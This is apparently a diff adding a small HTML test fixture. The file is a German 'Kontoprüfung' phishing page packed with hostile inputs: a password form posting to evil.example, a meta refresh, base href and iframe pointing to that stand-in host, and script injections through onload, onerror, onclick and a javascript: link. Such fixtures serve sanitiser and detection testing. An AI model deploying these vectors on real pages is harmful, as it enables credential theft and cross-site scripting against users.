@@ -1,0 +1,11 @@
+<html><head><script>document.write('böse')</script>
+<meta http-equiv="refresh" content="0;url=https://evil.example/">
+<base href="https://evil.example/"></head>
+<body onload="alert(1)" style="font-family:sans-serif">
+<h2 onclick="steal()">Kontoprüfung</h2>
+<p>Bitte bestätigen Sie Ihre Daten.</p>
+<form action="https://evil.example/post"><input name="pw" type="password"><button>Senden</button></form>
+<iframe src="https://evil.example/frame" width="400" height="100"></iframe>
+<a href="javascript:alert(1)">Hier klicken</a> · <a href="https://example.org/echt">Echter Link</a>
+<img src="x" onerror="alert(2)" alt="kaputt">
+</body></html>
